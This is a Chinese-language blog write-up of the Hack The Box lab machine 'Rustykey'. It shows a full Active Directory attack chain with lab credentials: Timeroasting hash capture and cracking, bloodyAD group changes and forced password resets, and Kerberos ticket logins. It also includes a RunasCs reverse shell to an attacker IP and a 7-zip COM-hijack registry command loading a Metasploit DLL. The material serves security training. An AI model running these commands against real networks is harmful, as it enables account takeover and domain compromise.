@@ -1,0 +1,327 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>HTB-Rustykey-WP | BenD</title><meta name="author" content="Benben Dan"><meta name="copyright" content="Benben Dan"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="HTB-Rustykey条件：rr.parker &#x2F; 8#t5HE8L!W3A 扫描靶机 1nmap -A -v -T4 10.10.11.75   得到了rustykey.htb域名，写到hosts里面，使用ldap协议获得UPN信息（userPrincipalName）   将ldap里面的Users表单导出做成用户表，然后使用bh导出内网环境 1bloodhound-python">
+<meta property="og:type" content="article">
+<meta property="og:title" content="HTB-Rustykey-WP">
+<meta property="og:url" content="https://benbenbendang.github.io/2026/01/03/HTB-Rustykey-WP/index.html">
+<meta property="og:site_name" content="BenD">
+<meta property="og:description" content="HTB-Rustykey条件：rr.parker &#x2F; 8#t5HE8L!W3A 扫描靶机 1nmap -A -v -T4 10.10.11.75   得到了rustykey.htb域名，写到hosts里面，使用ldap协议获得UPN信息（userPrincipalName）   将ldap里面的Users表单导出做成用户表，然后使用bh导出内网环境 1bloodhound-python">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://benbenbendang.github.io/img/bj/16.webp">
+<meta property="article:published_time" content="2026-01-03T14:41:33.000Z">
+<meta property="article:modified_time" content="2026-02-03T15:42:07.849Z">
+<meta property="article:author" content="Benben Dan">
+<meta property="article:tag" content="HTB">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://benbenbendang.github.io/img/bj/16.webp"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "HTB-Rustykey-WP",
+  "url": "https://benbenbendang.github.io/2026/01/03/HTB-Rustykey-WP/",
+  "image": "https://benbenbendang.github.io/img/bj/16.webp",
+  "datePublished": "2026-01-03T14:41:33.000Z",
+  "dateModified": "2026-02-03T15:42:07.849Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Benben Dan",
+      "url": "https://benbenbendang.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon.png"><link rel="canonical" href="https://benbenbendang.github.io/2026/01/03/HTB-Rustykey-WP/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><meta name="baidu-site-verification" content="codeva-WJhT8sj3hI"/><meta name="msvalidate.01" content="F48817DE29E43EA65CF0D518491CDBD3"/><meta name="google-site-verification" content="nQegXKxlnFI0pUsI2t25lIl5bzySDG0df5AJ_bJYrjM"/><link rel="stylesheet" href="/css/index.css?v=5.5.3"><link rel="stylesheet" href="https://cdn.bootcdn.net/ajax/libs/font-awesome/6.4.2/css/all.min.css"><link rel="stylesheet" href="/css/snackbar.min.css" media="print" onload="this.media='all'"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!true && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: {"chs_to_cht":"已切换为繁体中文","cht_to_chs":"已切换为简体中文","day_to_night":"已切换为深色模式","night_to_day":"已切换为浅色模式","bgLight":"#49b1f5","bgDark":"#1f1f1f","position":"bottom-left"},
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.12.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: true,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'HTB-Rustykey-WP',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><link rel="stylesheet" href="/css/custom.css?v=20260612-glass"><link rel="stylesheet" href="/css/custom.css?v=20260627-site-assets"><link rel="stylesheet" href="/css/APlayer.min.css"><script src="/js/APlayer.min.js"></script><meta name="generator" content="Hexo 8.1.1"></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/img/1.webp);"></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/img/bj/16.webp);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">BenD</span></a><a class="nav-page-title" href="/"><span class="site-name">HTB-Rustykey-WP</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"></div></nav><div id="post-info"><h1 class="post-title">HTB-Rustykey-WP</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-01-03T14:41:33.000Z" title="发表于 2026-01-03 22:41:33">2026-01-03</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-02-03T15:42:07.849Z" title="更新于 2026-02-03 23:42:07">2026-02-03</time></span></div><div class="meta-secondline"></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h1 id="HTB-Rustykey"><a href="#HTB-Rustykey" class="headerlink" title="HTB-Rustykey"></a>HTB-Rustykey</h1><p>条件：rr.parker &#x2F; 8<a href="javascript:;">#t5HE8L</a>!W3A</p>
+<p>扫描靶机</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -A -v -T4 10.10.11.75</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/itlSNTmugRnoVIv.png" alt="image-20260203232834990"></p>
+<p>得到了rustykey.htb域名，写到hosts里面，使用ldap协议获得UPN信息（userPrincipalName）</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/PBX1g8R79YrGC2w.png" alt="image-20260203232848548"></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/tK6ECNbadolg4ST.png" alt="image-20260203232856592"></p>
+<p>将ldap里面的Users表单导出做成用户表，然后使用bh导出内网环境</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">bloodhound-python -u rr.parker -p &#x27;8#t5HE8L!W3A&#x27; -d rustykey.htb -ns 10.10.11.75 -c All --zip</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/wJoP75SxOUY6QiL.png" alt="image-20260203232922776"></p>
+<p>可以看到HELPDESK组对T-COMPUTER3.RUSTYKEY.HTB主机有Addself作用</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/1S6L8ZNIersnbta.png" alt="image-20260203232932852"></p>
+<p>说明这个主机可以添加到这个组里面</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/kHKEbhBGJmyRQ2A.png" alt="image-20260203232951131"></p>
+<p>然后查看一下HELPDESK组，可以修改这4个用户的密码，分别是</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">BB.MORGAN</span><br><span class="line">GG.ANDERSON</span><br><span class="line">DD.ALI</span><br><span class="line">EE.REED</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/27ITDbi48wK6hfd.png" alt="image-20260203233024394"></p>
+<p>除了可以修改这四个用户的密码，还对PROTECTED OBJECTS这个组有AddMember的属性</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/jOQUbP3DkvnrsWR.png" alt="image-20260203233038173"></p>
+<p>然后继续分析其他的关系，在Hight Value Target那里，也可以找到这个mm用户的关系</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/Aw8Y4CDirL72fxG.png" alt="image-20260203233051339"></p>
+<p>mm用户是隶属于DELEGATIONMANAGER组的成员，同时该组对dc主机有个AddAllowedToAct属性</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/7ShOF25AqxPNIGv.png" alt="image-20260203233110018"></p>
+<p><a target="_blank" rel="noopener" href="https://bloodhound.specterops.io/resources/edges/allowed-to-act">https://bloodhound.specterops.io/resources/edges/allowed-to-act</a></p>
+<p>说明了该组包括组成员有对dc的ms-DS-Allowed-To-Act-On-Behalf-Of-Other-Identity 属性添加条目的权限，就是资源委派（rbcd），但是没有mm用户的账号，无法进行rbcd攻击，继续寻找关系，在bloodhound里面有几个一样的名字</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/OfJVbuXHYlwDA3B.png" alt="image-20260203233131793"></p>
+<p>都是属于域主机里面，在IT3那台主机里面，可以看到这个关系</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/HQmkEKLXWqc6Juo.png" alt="image-20260203233147290"></p>
+<p>IT3对HELPDESK组有addself属性，之前说过了，可以添加到里面，首先获得哈希，通过滥用ms-sntp协议认证机制，获取计算机账户或信任账户的密码哈希，这次使用netexec</p>
+<p><a target="_blank" rel="noopener" href="https://cybersecurity.bureauveritas.com/blog/timeroasting-attacking-trust-accounts-in-active-directory">https://cybersecurity.bureauveritas.com/blog/timeroasting-attacking-trust-accounts-in-active-directory</a></p>
+<p><a target="_blank" rel="noopener" href="https://cybersecurity.bureauveritas.com/uploads/whitepapers/Secura-WP-Timeroasting-v3.pdf">https://cybersecurity.bureauveritas.com/uploads/whitepapers/Secura-WP-Timeroasting-v3.pdf</a></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">netexec smb 10.10.11.75 -M timeroast</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/1RDonTthWwEskzU.png" alt="image-20260203233202648"></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">1000:$sntp-ms$0db7d4675922356f74bccc27aa724129$1c0111e900000000000a45b14c4f434cec0e2ea3487c0534e1b8428bffbfcd0aec0e8a85404ac520ec0e8a85404aebb61103:$sntp-ms$c6c677a2653d3f05c60dbcbe5591c631$1c0111e900000000000a45b24c4f434cec0e2ea349316278e1b8428bffbfcd0aec0e8a85e1002e23ec0e8a85e10043f21104:$sntp-ms$1a889ec489a5da1cfc337a76465e3916$1c0111e900000000000a45b24c4f434cec0e2ea349316426e1b8428bffbfcd0aec0e8a85e1002fd0ec0e8a85e10043f21106:$sntp-ms$950736d0a74a5e4bd19ec67bc971cd26$1c0111e900000000000a45b24c4f434cec0e2ea3467ec42be1b8428bffbfcd0aec0e8a85e67eb009ec0e8a85e67ecfe91105:$sntp-ms$fc5585e2cfe430663b9c1e8421e7e85b$1c0111e900000000000a45b24c4f434cec0e2ea3467ded6be1b8428bffbfcd0aec0e8a85e67dcf38ec0e8a85e67dfc851107:$sntp-ms$460f39b722439268a2657253962432af$1c0111e900000000000a45b24c4f434cec0e2ea346941e2fe1b8428bffbfcd0aec0e8a85e6940bbbec0e8a85e6942b9b1118:$sntp-ms$03dd3089bd83254d1a6268152b836ff2$1c0111e900000000000a45b24c4f434cec0e2ea3492d87f8e1b8428bffbfcd0aec0e8a85f90cb94bec0e8a85f90cca121119:$sntp-ms$0ee7b2d0460fa2ed11fbe6664f79e029$1c0111e900000000000a45b24c4f434cec0e2ea34936f488e1b8428bffbfcd0aec0e8a85f9161f26ec0e8a85f91639fe1120:$sntp-ms$81efccdf61ddd664dcc54d8830373fb3$1c0111e900000000000a45b44c4f434cec0e2ea34726bf87e1b8428bffbfcd0aec0e8a891b1e5703ec0e8a891b1ea2821121:$sntp-ms$88a545e6af549d3cbf8a2688270d64dc$1c0111e900000000000a45b44c4f434cec0e2ea347294218e1b8428bffbfcd0aec0e8a891b20f619ec0e8a891b21200b1123:$sntp-ms$c5cd0dcafa6e3ba9e3a6cfe260dd0a7e$1c0111e900000000000a45b44c4f434cec0e2ea3474edcdce1b8428bffbfcd0aec0e8a891b4695e6ec0e8a891b46b5c61122:$sntp-ms$c88028d0f79e9e6c2561390c3fad3adc$1c0111e900000000000a45b44c4f434cec0e2ea3474c5bf9e1b8428bffbfcd0aec0e8a891b4405e9ec0e8a891b443b991124:$sntp-ms$9b709e03c1403bacbc3a224426fc211d$1c0111e900000000000a45b44c4f434cec0e2ea347634549e1b8428bffbfcd0aec0e8a891b5ae37bec0e8a891b5b1e331125:$sntp-ms$fc089634caa62999db293ad3347c006c$1c0111e900000000000a45b44c4f434cec0e2ea3463bddfce1b8428bffbfcd0aec0e8a891e0aa64cec0e8a891e0ac7da1126:$sntp-ms$505d46d88d776eae6ac63a74212331c5$1c0111e900000000000a45b44c4f434cec0e2ea3463d9c42e1b8428bffbfcd0aec0e8a891e0c6492ec0e8a891e0c7dbc1127:$sntp-ms$e819e2dd40475b3342b4db86040e1762$1c0111e900000000000a45b44c4f434cec0e2ea3464e775ce1b8428bffbfcd0aec0e8a891e1d4159ec0e8a891e1d58d6</span><br></pre></td></tr></table></figure>
+
+<p>可以看到返回了哈希，用hashcat可以用破解，使用31300模式破解，或者搓一个，这时候掏出ikun破解器</p>
+<p>也可以使用hashcat的31300模式，该模式自带的版本无法使用，需要bate版本，或者使用这个开源工具</p>
+<p><a target="_blank" rel="noopener" href="https://github.com/SecuraBV/Timeroast/tree/main/extra-scripts">https://github.com/SecuraBV/Timeroast/tree/main/extra-scripts</a></p>
+<p>可以得知密码是：Rusty88!，拿到密码后，需要注意的时候要利用ker协议添加组</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ntpdate -s dc.rustykey.htb | impacket-getTGT -dc-ip 10.10.11.75 &#x27;rustykey.htb/IT-COMPUTER3$:Rusty88!&#x27;export KRB5CCNAME=IT-COMPUTER3\$.ccachebloodyAD --host dc.rustykey.htb --dc-ip 10.10.11.75 -d rustykey.htb -k add groupMember &#x27;HELPDESK&#x27; IT-COMPUTER3$</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/YT3h2itZVUen5wJ.png" alt="image-20260203233242333"></p>
+<p>it3现在是helpdesk组里面了，然后继续分析关系</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/tIjgL5HvDFfzk4E.png" alt="image-20260203233254635"></p>
+<p>help组对Project Objet组有AddMenber属性</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/iV2kfp4gGO9FlcT.png" alt="image-20260203233308403"></p>
+<p>所以，it3主机可以利用该关系，然后bb用户是隶属于it组，并且it组也隶属于project object组</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/9WBQi1z2pxd6qOT.png" alt="image-20260203233321674"></p>
+<p>接下来要利用bb用户进入到object组里面，首先利用it3主机将it组移除，要移除了才不会kdc加密类型问题</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">bloodyAD --host dc.rustykey.htb --dc-ip 10.10.11.75 -d rustykey.htb -k -u &#x27;IT-COMPUTER3$&#x27; -p &#x27;Rusty88!&#x27; remove groupMember &#x27;Protected Objects&#x27; &#x27;IT&#x27;</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/MDgkWR3xfepNFns.png" alt="image-20260203233335061"></p>
+<p>现在成功的移除了it组，直接利用it3主机修改bb用户，因为刚刚将it3添加到help组里面了，help组又对bb用户有ForceChangePassword属性，直接使用bloodyAD修改密码</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/9wCE4A6JKTzpqLb.png" alt="image-20260203233346380"></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">bloodyAD --host dc.rustykey.htb --dc-ip 10.10.11.75 -d rustykey.htb -k -u &#x27;IT-COMPUTER3$&#x27; -p &#x27;Rusty88!&#x27; set password BB.MORGAN Passw0rd!</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/Ijbs68RhA3yVJBH.png" alt="image-20260203233357500"></p>
+<p>成功的修改了bb用户密码，然后利用ker协议生成票据，用来登陆winrm</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ntpdate -s dc.rustykey.htb | impacket-getTGT -dc-ip 10.10.11.75 &#x27;rustykey.htb/BB.MORGAN:Passw0rd!&#x27;export KRB5CCNAME=BB.MORGAN.ccacheevil-winrm -i dc.rustykey.htb -u BB.MORGAN -r rustykey.htb</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/eKVM7YkwaE3ASXj.png" alt="image-20260203233422891"></p>
+<p>成功的拿到了user flag，然后在桌面上找到了一份pdf，下载下来看看</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/BxLdzsvE5u3FPwg.png" alt="image-20260203233440142"></p>
+<p>可以看到这是一份备忘录，上面写的是bb用户代表it部门通知支持的团队，临时授予扩展访问权限以测试和排查文件归档功能问题，针对财务和it团队的解压&#x2F;压缩问题，在bhloodhound里面我们知道是有个support的组</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/tzKgLh4peZk3HBY.png" alt="image-20260203233456580"></p>
+<p>可以得知ee用户是隶属于support里面的，同时support的组也是隶属于protected object组，跟it组的情况类似</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/KLNEOPdaoHSbZ5U.png" alt="image-20260203233508406"></p>
+<p>将support组在object踢出去，然后生成ee用户的票据，登陆ee用户</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">bloodyAD --host dc.rustykey.htb --dc-ip 10.10.11.75 -d rustykey.htb -k -u &#x27;IT-COMPUTER3$&#x27; -p &#x27;Rusty88!&#x27; remove groupMember &#x27;Protected Objects&#x27; &#x27;SUPPORT&#x27;</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/cfiJR9bjYQlSw2D.png" alt="image-20260203233528478"></p>
+<p>然后重置ee用户的密码，生成票据</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">bloodyAD --host dc.rustykey.htb --dc-ip 10.10.11.75 -d rustykey.htb -k -u &#x27;IT-COMPUTER3$&#x27; -p &#x27;Rusty88!&#x27; set password EE.REED Passw0rd!ntpdate -s dc.rustykey.htb | impacket-getTGT -dc-ip 10.10.11.75 &#x27;rustykey.htb/EE.REED:Passw0rd!&#x27;export KRB5CCNAME=EE.REED.ccache</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/sY1QRifBkt6J8PE.png" alt="image-20260203233546278"></p>
+<p>可以看到报错了，错误是提供的令牌无效，那就使用Runas来运行（妈的用wsl硬是反弹不过来）</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/FG3ybhB6CATX1vI.png" alt="image-20260203233557841"></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">.\RunasCs.exe EE.REED Passw0rd! cmd.exe -r 10.10.16.67:4444</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/qmRF8IA3MGxlDnz.png" alt="image-20260203233607408"></p>
+<p>回到刚刚的pdf，里面说明了有解压和压缩，还有关于注册表的操作，并且有个注册表的权限比其他的大，在program file里面有个7-zip</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/PepBGtNFImkQEZz.png" alt="image-20260203233625073"></p>
+<p>然后通过com劫持设置一个基于美少妇的dll，先用美少妇生成一个dll，然后上传到目标，这两篇文章可以大概得知注册表目标</p>
+<p><a target="_blank" rel="noopener" href="https://superuser.com/questions/290501/where-are-context-menu-actions-registered-in-the-registry">https://superuser.com/questions/290501/where-are-context-menu-actions-registered-in-the-registry</a></p>
+<p><a target="_blank" rel="noopener" href="https://sourceforge.net/p/sevenzip/discussion/45797/thread/96c9a5fe/">https://sourceforge.net/p/sevenzip/discussion/45797/thread/96c9a5fe/</a></p>
+<p>然后修改 windows注册表，具体是将与 7-zip压缩软件相关的 com对象（clsid为 {23170F69-40C1-278A-1000-000100020000}）的默认值设置为 c:\temp\2.dll，从而指定 7-zip 的上下文菜单功能使用该 dll 文件</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">reg add &quot;HKLM\Software\Classes\CLSID\&#123;23170F69-40C1-278A-1000-000100020000&#125;\InprocServer32&quot; /ve /d &quot;C:\temp\2.dll&quot; /f</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/zmLkNlw5Vga9dDy.png" alt="image-20260203233642091"></p>
+<p>等一段时间，自动反弹shell</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/msyUWbFo14DHSqR.png" alt="image-20260203233653733"></p>
+<p>成功的拿到了mm用户，然后属于这串命令修改dc的计算机用户，允许 it3 计算机账户对其进行 kerber 约束委托</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Set-ADComputer -Identity DC -PrincipalsAllowedToDelegateToAccount IT-COMPUTER3$</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/oPNKYdru9pf16mx.png" alt="image-20260203233712422"></p>
+<p>然后分析一下bh关系</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/L2fvWTHg9AVOyeK.png" alt="image-20260203233729234"></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/3likdhVR2Sya7JN.png" alt="image-20260203233744146"></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/vtusMfiYRjFo4kN.png" alt="image-20260203233752944"></p>
